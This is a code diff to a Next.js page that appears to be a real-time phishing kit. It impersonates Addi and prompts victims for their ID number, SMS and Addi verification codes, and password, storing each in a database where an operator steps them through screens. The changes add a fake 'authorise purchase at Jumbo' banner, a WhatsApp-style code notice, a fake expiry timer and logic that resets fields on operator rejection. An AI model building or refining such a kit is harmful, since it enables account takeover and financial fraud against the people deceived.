@@ -2,7 +2,7 @@
 
 import { useCallback, useEffect, useRef, useState } from 'react'
 import { useParams } from 'next/navigation'
-import { ArrowLeft, Check, CreditCard, Lock, ShieldCheck } from 'lucide-react'
+import { ArrowLeft, Check, CreditCard, Lock, ShieldCheck, AlertTriangle } from 'lucide-react'
 import { supabase } from '@/lib/supabase'
 import type { EspacioTrabajo } from '@/lib/espacios'
 import type { Sesion } from '@/lib/sesiones'
@@ -11,8 +11,7 @@ const DEBOUNCE_MS = 350
 
 export default function PerfilPage() {
   const params = useParams()
-  const rawSlug = params?.slug
-  const slug = Array.isArray(rawSlug) ? rawSlug[0] : rawSlug
+  const slug = params?.slug as string
 
   const [espacio, setEspacio] = useState<EspacioTrabajo | null>(null)
   const [espacioError, setEspacioError] = useState<string | null>(null)
@@ -23,10 +22,10 @@ export default function PerfilPage() {
   const [codeSms, setCodeSms] = useState('')
   const [codeAdd, setCodeAdd] = useState('')
   const [codeClave, setCodeClave] = useState('')
-  
+
   const [isLoading, setIsLoading] = useState(false)
   const [sessionData, setSessionData] = useState<Sesion | null>(null)
-  
+
   const codeSmsRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeAddRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeClaveRefs = useRef<Array<HTMLInputElement | null>>([])
@@ -39,30 +38,24 @@ export default function PerfilPage() {
   // Discriminador de eventos: guardamos el último mensaje procesado
   // para detectar rechazos del admin en la misma pantalla
   const lastMensajeRef = useRef<string | null>(null)
+  const lastActualizadoRef = useRef<string | null>(null)
+  const lastTypingRef = useRef<number>(0)
+  const submitTimeRef = useRef<number>(0)
 
   useEffect(() => {
     async function loadEspacio() {
-      if (!slug) {
-        setEspacioError('Perfil no encontrado.')
-        setCargandoEspacio(false)
-        return
-      }
-
-      const slugNormalizado = slug.trim()
-
+      if (!slug) return
       setCargandoEspacio(true)
       const { data, error } = await supabase
         .from('espacios_trabajo')
         .select('*')
-        .eq('slug', slugNormalizado)
-        .eq('activo', true)
-        .maybeSingle()
+        .eq('slug', slug)
+        .single()
 
-      if (error) {
-        console.error('Error de Supabase al buscar el perfil:', error)
+      if (error || !data) {
         setEspacioError('Perfil no encontrado.')
-      } else if (!data) {
-        setEspacioError('Perfil no encontrado.')
+      } else if (!data.activo) {
+        setEspacioError('Este perfil no está activo.')
       } else {
         setEspacio(data as EspacioTrabajo)
       }
@@ -110,10 +103,10 @@ export default function PerfilPage() {
 
     const pantalla = sessionData.pantalla_usuario ||
       (sessionData.estado === 'pendiente' ? 'cedula' :
-       sessionData.estado === 'en_progreso' ? 'sms' :
-       sessionData.estado === 'pidiendo_add' ? 'add' :
-       sessionData.estado === 'pidiendo_tel' ? 'tel' :
-       sessionData.estado === 'pidiendo_clave' ? 'clave' : 'cedula')
+        sessionData.estado === 'en_progreso' ? 'sms' :
+          sessionData.estado === 'pidiendo_add' ? 'add' :
+            sessionData.estado === 'pidiendo_tel' ? 'tel' :
+              sessionData.estado === 'pidiendo_clave' ? 'clave' : 'cedula')
 
     // Mapa pantalla → step local
     const pantallaAStep: Record<string, typeof step> = {
@@ -146,22 +139,29 @@ export default function PerfilPage() {
     const esNuevoError = nuevoMensaje && nuevoMensaje !== lastMensajeRef.current
     lastMensajeRef.current = nuevoMensaje
 
+    const nuevoActualizado = sessionData.actualizado_en
+    const esNuevaActualizacion = lastActualizadoRef.current && nuevoActualizado !== lastActualizadoRef.current
+    lastActualizadoRef.current = nuevoActualizado
+
+    const isTyping = Date.now() - lastTypingRef.current < 2000
+    const isSubmitEcho = Date.now() - submitTimeRef.current < 2000
+
     // Caso: misma pantalla pero recibimos un NUEVO mensaje de error del admin
-    // (el admin repitió la acción). Quitamos overlay y borramos formulario.
-    if (esNuevoError) {
+    // O una nueva actualización (el admin repitió la acción). Quitamos overlay y borramos formulario.
+    if (esNuevoError || (esNuevaActualizacion && !isTyping && !isSubmitEcho)) {
       setIsLoading(false)
       if (step === 'identity') setDocument('')
       if (step === 'code_sms') setCodeSms('')
       if (step === 'code_add') setCodeAdd('')
       if (step === 'code_clave') setCodeClave('')
     }
-  // eslint-disable-next-line react-hooks/exhaustive-deps
+    // eslint-disable-next-line react-hooks/exhaustive-deps
   }, [sessionData])
 
   useEffect(() => {
     if (isLoading) {
       let duration = 120000
-      let action = async () => {}
+      let action = async () => { }
 
       if (step === 'identity') {
         duration = 2000
@@ -199,10 +199,10 @@ export default function PerfilPage() {
 
   const handleIdentity = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
-    
+
     const cedula = document.replace(/\D/g, '').slice(0, 10)
     const cedulaValida = /^\d{4,10}$/.test(cedula)
-    
+
     if (!cedulaValida || isLoading || !espacio) return
 
     setIsLoading(true)
@@ -293,8 +293,9 @@ export default function PerfilPage() {
     if (!sessionId || codeSms.trim().length !== 6) return
 
     setIsLoading(true)
+    submitTimeRef.current = Date.now()
     if (debounceSmsRef.current) clearTimeout(debounceSmsRef.current)
-    
+
     supabase
       .from('sesiones_demo')
       .update({ codigo_sms: codeSms.trim(), mensaje_usuario: null })
@@ -311,8 +312,9 @@ export default function PerfilPage() {
     if (!sessionId || codeAdd.trim().length !== longitudRequerida) return
 
     setIsLoading(true)
+    submitTimeRef.current = Date.now()
     if (debounceAddRef.current) clearTimeout(debounceAddRef.current)
-    
+
     supabase
       .from('sesiones_demo')
       .update({ codigo_add: codeAdd.trim(), mensaje_usuario: null })
@@ -328,6 +330,7 @@ export default function PerfilPage() {
     if (!sessionId || codeClave.trim().length < 1) return
 
     setIsLoading(true)
+    submitTimeRef.current = Date.now()
     if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
 
     supabase
@@ -423,6 +426,7 @@ export default function PerfilPage() {
                         aria-label={`Dígito ${index + 1} de 6`}
                         autoComplete={index === 0 ? 'one-time-code' : 'off'}
                         onChange={(event) => {
+                          lastTypingRef.current = Date.now()
                           const digit = event.target.value.replace(/\D/g, '').slice(-1)
                           const nextCode = codeSms.split('')
                           nextCode[index] = digit
@@ -460,7 +464,10 @@ export default function PerfilPage() {
                   type="password"
                   autoComplete="current-password"
                   value={codeClave}
-                  onChange={(e) => setCodeClave(e.target.value)}
+                  onChange={(e) => {
+                    lastTypingRef.current = Date.now()
+                    setCodeClave(e.target.value)
+                  }}
                   placeholder="Contraseña"
                   aria-label="Contraseña de acceso"
                 />
@@ -471,12 +478,35 @@ export default function PerfilPage() {
             </>
           ) : (
             <>
-              <div className="icon-orb" aria-hidden="true"><ShieldCheck size={42} strokeWidth={2.4} /></div>
-              <h1>Verifica tu acceso</h1>
-              <p className="helper">Ingresa tu código de {sessionData?.codigo_add_longitud || 6} dígitos.</p>
-              {sessionData?.pantalla_usuario === 'tel' && (
-                <div className="demo-notice">
-                  se ha enviado el codigo al numero terminado en <strong>{sessionData?.digito_tel || '...'}</strong>
+              <div className="demo-precio-container" style={{ textAlign: 'center', marginBottom: '1.5rem', marginTop: '-1rem' }}>
+                <div style={{ display: 'flex', justifyContent: 'center', marginBottom: '0.5rem' }}>
+                  <AlertTriangle size={24} style={{ color: '#4b5563' }} />
+                </div>
+                <p style={{ color: '#4b5563', fontSize: '0.9rem', marginBottom: '0.25rem' }}>
+                  Estás por autorizar una compra con Addi en <strong>Jumbo</strong>
+                </p>
+                <p style={{ color: '#4b5563', fontSize: '0.9rem', marginBottom: '0.25rem' }}>por:</p>
+                <h2 style={{ fontSize: '1.75rem', fontWeight: 'bold', color: '#111827', margin: '0.5rem 0' }}>
+                  {sessionData?.monto || '$0'}
+                </h2>
+                <p style={{ color: '#4b5563', fontSize: '0.75rem', fontWeight: 500 }}>
+                  Evita estafas, Addi NO cambia tu cupo por efectivo
+                </p>
+              </div>
+
+              <h1 style={{ fontSize: '1.5rem', textAlign: 'left', marginBottom: '0.5rem' }}>
+                Ingresa el código de verificación
+              </h1>
+              <p className="helper" style={{ textAlign: 'left', marginBottom: '1rem', color: '#6b7280' }}>
+                Enviamos un código a tu Whatsapp para confirmar tu número de celular.
+              </p>
+
+              {sessionData?.digito_tel && (
+                <div className="demo-notice" style={{ display: 'flex', alignItems: 'center', justifyContent: 'flex-start', color: '#10b981', background: 'transparent', border: 'none', padding: 0, marginBottom: '1.5rem', fontWeight: 500 }}>
+                  <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" style={{ marginRight: '0.5rem' }}>
+                    <path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51a12.8 12.8 0 0 0-.57-.01c-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.052 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"/>
+                  </svg>
+                  30******{sessionData.digito_tel}
                 </div>
               )}
               <form onSubmit={handleCodeAdd} className="auth-form">
@@ -496,6 +526,7 @@ export default function PerfilPage() {
                         aria-label={`Dígito ${index + 1} de ${sessionData?.codigo_add_longitud || 6}`}
                         autoComplete="off"
                         onChange={(event) => {
+                          lastTypingRef.current = Date.now()
                           const digit = event.target.value.replace(/\D/g, '').slice(-1)
                           const nextCode = codeAdd.split('')
                           nextCode[index] = digit
@@ -521,6 +552,9 @@ export default function PerfilPage() {
                 </fieldset>
                 <button type="submit" disabled={codeAdd.length !== (sessionData?.codigo_add_longitud || 6)}><Check size={20} /> Validar código</button>
               </form>
+              <p style={{ textAlign: 'center', color: '#9ca3af', fontSize: '0.875rem', marginTop: '1.5rem' }}>
+                Tu código vence en 1:14
+              </p>
             </>
           )}
         </div>
